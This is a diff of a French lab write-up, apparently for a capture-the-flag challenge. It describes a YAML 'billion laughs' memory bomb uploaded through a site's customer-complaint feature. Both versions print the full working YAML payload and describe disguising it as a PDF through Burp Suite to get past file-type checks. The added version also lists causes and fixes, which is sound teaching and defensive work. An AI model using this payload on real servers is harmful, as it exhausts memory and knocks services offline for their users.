@@ -1,20 +1,82 @@
-memory bomb
+# Memory Bomb (Billion Laughs Attack)
 
-on sait que la faille vient du customer complain car c'est la qu'on peut uploader des fichiers.
-on peut uploader des pdf, des xml des zip et de yaml.
+- **Catégorie** : Insecure Deserialization / Denial of Service
+- **Difficulté** : 5
+- **Tags** : YAML Bomb, Billion Laughs, DoS, Resource Exhaustion
 
-on va utiliser les yaml mais déguisé en pdf pour tromper les défenses du site:
-cad quon envoie un fichier .pdf mais qu'on modifie dans burpsuite (jai essayé sans passé par le pdf mais ça n'a pas marché).
-on met :
+## Méthodologie
 
-a: &a [_,_,_,_,_,_,_,_,_,_,_,_,_,_,_]
-b: &b [*a,*a,*a,*a,*a,*a,*a,*a,*a,*a]
-c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b,*b]
-d: &d [*c,*c,*c,*c,*c,*c,*c,*c,*c,*c]
-e: &e [*d,*d,*d,*d,*d,*d,*d,*d,*d,*d]
-f: &f [*e,*e,*e,*e,*e,*e,*e,*e,*e,*e]
-g: &g [*f,*f,*f,*f,*f,*f,*f,*f,*f,*f]
-h: &h [*g,*g,*g,*g,*g,*g,*g,*g,*g,*g]
-i: &i [*h,*h,*h,*h,*h,*h,*h,*h,*h,*h]
+1. Identification du point d'entrée vulnérable
+   - Feature : Customer Complaints (upload de fichiers)
+   - Formats acceptés : PDF, XML, ZIP, YAML
 
-ce script déclare une variable a, qui contient 10 valeurs (_,_,_,...) puis déclare une variable b qui contient 10x a et ainsi de suite jusqu'a faire une liste de 1.5 milliards déléments, et quand le serveur parse le yaml il doit donc les stocker et le serveur n'a pas suffisament de RAM et BOOM! timeout.
+2. Choix de l'attaque YAML Bomb
+   - Technique : Billion Laughs Attack (expansion exponentielle)
+   - Déguisement : Fichier .PDF (pour tromper les défenses)
+
+3. Upload via Burp Suite
+   - Action : Upload d'un fichier .pdf
+   - Interception : Modifier le contenu dans Burp Suite
+   - Note : Upload direct de YAML n'a pas fonctionné
+
+4. Payload YAML Bomb
+   ```yaml
+   a: &a [_,_,_,_,_,_,_,_,_,_,_,_,_,_,_]
+   b: &b [*a,*a,*a,*a,*a,*a,*a,*a,*a,*a]
+   c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b,*b]
+   d: &d [*c,*c,*c,*c,*c,*c,*c,*c,*c,*c]
+   e: &e [*d,*d,*d,*d,*d,*d,*d,*d,*d,*d]
+   f: &f [*e,*e,*e,*e,*e,*e,*e,*e,*e,*e]
+   g: &g [*f,*f,*f,*f,*f,*f,*f,*f,*f,*f]
+   h: &h [*g,*g,*g,*g,*g,*g,*g,*g,*g,*g]
+   i: &i [*h,*h,*h,*h,*h,*h,*h,*h,*h,*h]
+   ```
+
+5. Mécanisme de l'attaque
+   - `a` contient 15 éléments
+   - `b` contient 10×a = 150 éléments
+   - Expansion exponentielle jusqu'à `i`
+   - Résultat final : **~1.5 milliards d'éléments**
+   - Le parser YAML doit les charger en mémoire
+   - RAM insuffisante → **Timeout/Crash du serveur**
+
+## Vulnérabilité
+
+- **Type** : Insecure Deserialization + Resource Exhaustion
+- **Composant affecté** : Backend - Parser YAML
+- **Sévérité** : Critique
+- **Cause** : 
+  - Parser YAML sans limitation de profondeur/expansion
+  - Absence de protection contre les entity expansion attacks
+  - Validation de type de fichier insuffisante (bypass via spoofing)
+
+## Risques
+
+- **Denial of Service (DoS) complet**
+- Crash du serveur par épuisement mémoire
+- Indisponibilité du service
+- Potentiel pour attaque distribuée (DDoS)
+- Impact métier : Perte de service, perte de revenus, réputation endommagée
+
+## Actions
+
+- **Correction** : 
+  - **URGENT** : Désactiver le parsing YAML ou utiliser un parser safe
+  - Limiter la profondeur d'expansion (max depth)
+  - Limiter la taille maximale après expansion
+  - Valider le contenu réel des fichiers (magic bytes)
+  - Timeout strict sur le parsing
+  - Isolation du parsing (containers, sandboxing)
+  
+- **Prévention** : 
+  - Éviter YAML pour les uploads utilisateurs (préférer JSON)
+  - Implémenter des quotas de ressources (memory limits)
+  - Monitoring des ressources serveur
+  - Rate limiting strict sur les uploads
+  - WAF avec détection de patterns d'attaque
+  - Tests de charge et de résilience réguliers
+  - Alertes sur utilisation anormale de ressources
+
+## Conclusion
+
+- Compétences acquises : Exploitation d'une YAML Bomb (Billion Laughs Attack) pour DoS via expansion exponentielle, démontrant les risques critiques des parsers non sécurisés.
